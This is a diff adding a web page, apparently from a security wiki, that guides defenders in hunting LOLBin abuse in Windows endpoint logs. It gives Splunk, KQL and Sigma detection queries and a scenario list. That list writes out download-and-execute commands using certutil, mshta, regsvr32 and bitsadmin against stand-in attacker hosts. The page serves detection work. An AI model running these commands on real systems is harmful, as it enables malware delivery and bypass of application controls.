@@ -1,0 +1,250 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Hunting for LOLBins Execution in Endpoint Logs | risks.dev</title>
+<meta name="description" content="Hunts for LOLBins (Living Off the Land Binaries) abuse, mapped to MITRE T1218, by analyzing endpoint process-creation logs for suspicious execution...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/hunting-for-lolbins-execution-in-endpoint-logs">
+<meta property="og:title" content="Hunting for LOLBins Execution in Endpoint Logs | risks.dev">
+<meta property="og:description" content="Hunts for LOLBins (Living Off the Land Binaries) abuse, mapped to MITRE T1218, by analyzing endpoint process-creation logs for suspicious execution...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/hunting-for-lolbins-execution-in-endpoint-logs">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/threat-hunting">Threat hunting</a></nav>
+<h1>Hunting for LOLBins Execution in Endpoint Logs</h1>
+<p class="lead">Hunts for LOLBins (Living Off the Land Binaries) abuse, mapped to MITRE T1218, by analyzing endpoint process-creation logs for suspicious execution patterns of legitimate Windows system binaries used for malicious purposes. Use when reviewing endpoint process telemetry for LOLBins-based defense evasion or building detections for signed-binary proxy execution.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-detection-queries">Detection Queries</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When hunting for fileless attack techniques that abuse built-in Windows binaries</li>
+<li>After threat intelligence indicates LOLBin-based campaigns targeting your industry</li>
+<li>When investigating alerts for suspicious use of certutil, mshta, rundll32, or regsvr32</li>
+<li>During purple team exercises testing detection of defense evasion techniques</li>
+<li>When assessing endpoint detection coverage for MITRE ATT&amp;CK T1218 sub-techniques</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Sysmon Event ID 1 (Process Creation) with full command-line logging</li>
+<li>Windows Security Event ID 4688 with command-line auditing enabled</li>
+<li>EDR telemetry with parent-child process relationships</li>
+<li>SIEM platform for query and correlation (Splunk, Elastic, Microsoft Sentinel)</li>
+<li>LOLBAS project reference (lolbas-project.github.io) for known abuse patterns</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<ol>
+<li><strong>Build LOLBin Watchlist</strong>: Compile a list of high-risk LOLBins from the LOLBAS project, prioritizing: certutil.exe, mshta.exe, rundll32.exe, regsvr32.exe, msbuild.exe, installutil.exe, cmstp.exe, wmic.exe, wscript.exe, cscript.exe, bitsadmin.exe, and powershell.exe.</li>
+<li><strong>Baseline Normal Usage</strong>: Establish what normal LOLBin usage looks like in your environment by profiling command-line arguments, parent processes, and user contexts for each binary over 30 days.</li>
+<li><strong>Hunt for Anomalous Arguments</strong>: Search for LOLBins executed with unusual command-line arguments indicating abuse -- certutil with <code>-urlcache -decode -encode</code>, mshta with URL arguments, rundll32 loading DLLs from temp/user directories, regsvr32 with <code>/s /n /u /i:URL</code>.</li>
+<li><strong>Analyze Parent-Child Relationships</strong>: Identify unexpected parent processes spawning LOLBins -- for example, outlook.exe spawning mshta.exe, or winword.exe spawning certutil.exe indicates weaponized document delivery.</li>
+<li><strong>Check Execution from Unusual Paths</strong>: LOLBins executed from non-standard paths (copies placed in %TEMP%, user profile directories) suggest renamed binary abuse.</li>
+<li><strong>Correlate with Network Activity</strong>: Map LOLBin execution to outbound network connections (Sysmon Event ID 3) to identify download cradles and C2 callbacks.</li>
+<li><strong>Score and Prioritize</strong>: Rank findings by anomaly severity, combining suspicious arguments, unusual parent process, non-standard path, and network activity indicators.</li>
+</ol>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1218</td>
+<td>System Binary Proxy Execution</td>
+</tr>
+<tr>
+<td>T1218.001</td>
+<td>Compiled HTML File (mshta.exe)</td>
+</tr>
+<tr>
+<td>T1218.003</td>
+<td>CMSTP</td>
+</tr>
+<tr>
+<td>T1218.005</td>
+<td>Mshta</td>
+</tr>
+<tr>
+<td>T1218.010</td>
+<td>Regsvr32 (Squiblydoo)</td>
+</tr>
+<tr>
+<td>T1218.011</td>
+<td>Rundll32</td>
+</tr>
+<tr>
+<td>T1127.001</td>
+<td>MSBuild</td>
+</tr>
+<tr>
+<td>T1197</td>
+<td>BITS Jobs (bitsadmin.exe)</td>
+</tr>
+<tr>
+<td>T1140</td>
+<td>Deobfuscate/Decode Files (certutil.exe)</td>
+</tr>
+<tr>
+<td>T1059.001</td>
+<td>PowerShell</td>
+</tr>
+<tr>
+<td>T1059.005</td>
+<td>Visual Basic (wscript/cscript)</td>
+</tr>
+<tr>
+<td>LOLBAS</td>
+<td>Living Off the Land Binaries, Scripts and Libraries project</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Sysmon</td>
+<td>Process creation with command-line and hash logging</td>
+</tr>
+<tr>
+<td>CrowdStrike Falcon</td>
+<td>EDR with LOLBin detection analytics</td>
+</tr>
+<tr>
+<td>Microsoft Defender for Endpoint</td>
+<td>Built-in LOLBin abuse detection</td>
+</tr>
+<tr>
+<td>Splunk</td>
+<td>SPL-based process hunting and anomaly detection</td>
+</tr>
+<tr>
+<td>Elastic Security</td>
+<td>Pre-built LOLBin detection rules</td>
+</tr>
+<tr>
+<td>LOLBAS Project</td>
+<td>Reference database of LOLBin abuse techniques</td>
+</tr>
+<tr>
+<td>Sigma Rules</td>
+<td>Community detection rules for LOLBin abuse</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-detection-queries">Detection Queries</h2>
+<h3 id="s-splunk-high-risk-lolbin-execution">Splunk -- High-Risk LOLBin Execution</h3>
+<pre tabindex="0"><code>index=sysmon EventCode=1
+| where match(Image, &quot;(?i)(certutil|mshta|rundll32|regsvr32|msbuild|installutil|cmstp|bitsadmin)\.exe$&quot;)
+| eval suspicious=case(
+    match(CommandLine, &quot;(?i)certutil.*(-urlcache|-decode|-encode)&quot;), &quot;certutil_download_decode&quot;,
+    match(CommandLine, &quot;(?i)mshta.*(http|https|javascript|vbscript)&quot;), &quot;mshta_remote_exec&quot;,
+    match(CommandLine, &quot;(?i)rundll32.*\\\\(temp|appdata|users)&quot;), &quot;rundll32_unusual_dll&quot;,
+    match(CommandLine, &quot;(?i)regsvr32.*/s.*/n.*/u.*/i:&quot;), &quot;regsvr32_squiblydoo&quot;,
+    match(CommandLine, &quot;(?i)msbuild.*\\\\(temp|appdata|users)&quot;), &quot;msbuild_unusual_project&quot;,
+    match(CommandLine, &quot;(?i)bitsadmin.*/transfer&quot;), &quot;bitsadmin_download&quot;,
+    match(CommandLine, &quot;(?i)cmstp.*/s.*/ni&quot;), &quot;cmstp_uac_bypass&quot;,
+    1=1, &quot;normal&quot;
+)
+| where suspicious!=&quot;normal&quot;
+| table _time Computer User Image CommandLine ParentImage ParentCommandLine suspicious</code></pre>
+<h3 id="s-kql-microsoft-sentinel-lolbin-hunting">KQL -- Microsoft Sentinel LOLBin Hunting</h3>
+<pre tabindex="0"><code>DeviceProcessEvents
+| where Timestamp &gt; ago(7d)
+| where FileName in~ (&quot;certutil.exe&quot;, &quot;mshta.exe&quot;, &quot;rundll32.exe&quot;, &quot;regsvr32.exe&quot;,
+    &quot;msbuild.exe&quot;, &quot;installutil.exe&quot;, &quot;cmstp.exe&quot;, &quot;bitsadmin.exe&quot;)
+| where ProcessCommandLine matches regex @&quot;(?i)(urlcache|decode|encode|http://|https://|javascript:|vbscript:|/s\s+/n|/transfer)&quot;
+| project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
+    InitiatingProcessFileName, InitiatingProcessCommandLine
+| sort by Timestamp desc</code></pre>
+<h3 id="s-sigma-rule-suspicious-lolbin-command-line">Sigma Rule -- Suspicious LOLBin Command Line</h3>
+<pre tabindex="0"><code>title: Suspicious LOLBin Execution with Malicious Arguments
+status: experimental
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_certutil:
+        Image|endswith: '\certutil.exe'
+        CommandLine|contains:
+            - '-urlcache'
+            - '-decode'
+            - '-encode'
+    selection_mshta:
+        Image|endswith: '\mshta.exe'
+        CommandLine|contains:
+            - 'http://'
+            - 'https://'
+            - 'javascript:'
+    selection_regsvr32:
+        Image|endswith: '\regsvr32.exe'
+        CommandLine|contains|all:
+            - '/s'
+            - '/i:'
+    condition: 1 of selection_*
+level: high
+tags:
+    - attack.defense_evasion
+    - attack.t1218</code></pre>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<ol>
+<li><strong>Certutil Download Cradle</strong>: <code>certutil.exe -urlcache -split -f http://malicious.com/payload.exe %TEMP%\payload.exe</code> used to download malware bypassing proxy filters.</li>
+<li><strong>Mshta HTA Execution</strong>: <code>mshta.exe http://attacker.com/malicious.hta</code> executing remote HTA files containing VBScript or JScript payloads.</li>
+<li><strong>Regsvr32 Squiblydoo</strong>: <code>regsvr32 /s /n /u /i:http://attacker.com/file.sct scrobj.dll</code> executing remote SCT files to bypass application whitelisting.</li>
+<li><strong>Rundll32 DLL Proxy</strong>: <code>rundll32.exe C:\Users\user\AppData\Local\Temp\malicious.dll,EntryPoint</code> executing attacker DLLs via legitimate binary.</li>
+<li><strong>MSBuild Inline Task</strong>: <code>msbuild.exe C:\Temp\malicious.csproj</code> executing C# code embedded in project files to bypass application control.</li>
+<li><strong>BITS Transfer</strong>: <code>bitsadmin /transfer job /download /priority high http://attacker.com/malware.exe C:\Temp\update.exe</code> using BITS service for stealthy file download.</li>
+<li><strong>WMIC XSL Execution</strong>: <code>wmic process list /format:evil.xsl</code> executing JScript/VBScript from XSL stylesheets.</li>
+</ol>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>Hunt ID: TH-LOLBIN-[DATE]-[SEQ]
+Host: [Hostname]
+User: [Account context]
+LOLBin: [Binary name]
+Full Path: [Execution path]
+Command Line: [Full arguments]
+Parent Process: [Parent image and command line]
+Detection Category: [download_cradle/proxy_exec/uac_bypass/applocker_bypass]
+Network Activity: [Yes/No -- destination if applicable]
+Risk Level: [Critical/High/Medium/Low]</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/threat-hunting">Threat hunting</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>hunting-for-lolbins-execution-in-endpoint-logs</code></li>
+<li>MITRE ATT&amp;CK: T1046, T1057, T1082, T1083, T1027</li>
+<li>NIST CSF: DE.CM-01, DE.AE-02, DE.AE-07, ID.RA-05</li>
+<li>Tools: <a href="/wiki/security-tools#t-sysmon">Sysmon</a>, <a href="/wiki/security-tools#t-crowdstrike-falcon">CrowdStrike Falcon</a>, <a href="/wiki/security-tools#t-microsoft-defender-for-endpoint">Microsoft Defender for Endpoint</a>, <a href="/wiki/security-tools#t-splunk">Splunk</a>, <a href="/wiki/security-tools#t-elastic-security">Elastic Security</a>, <a href="/wiki/security-tools#t-lolbas-project">LOLBAS Project</a>, <a href="/wiki/security-tools#t-sigma-rules">Sigma Rules</a></li>
+<li><a href="/skills/hunting-for-lolbins-execution-in-endpoint-logs/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-living-off-the-land-with-lolbas">Detecting Living Off the Land with LOLBAS</a></li><li><a href="/wiki/guides/detecting-living-off-the-land-attacks">Detecting Living Off the Land Attacks</a></li><li><a href="/wiki/guides/hunting-for-living-off-the-land-binaries">Hunting for Living-off-the-Land Binaries (LOLBins)</a></li><li><a href="/wiki/guides/hunting-for-persistence-via-wmi-subscriptions">Hunting for Persistence via WMI Subscriptions</a></li><li><a href="/wiki/guides/hunting-for-suspicious-scheduled-tasks">Hunting for Suspicious Scheduled Tasks</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
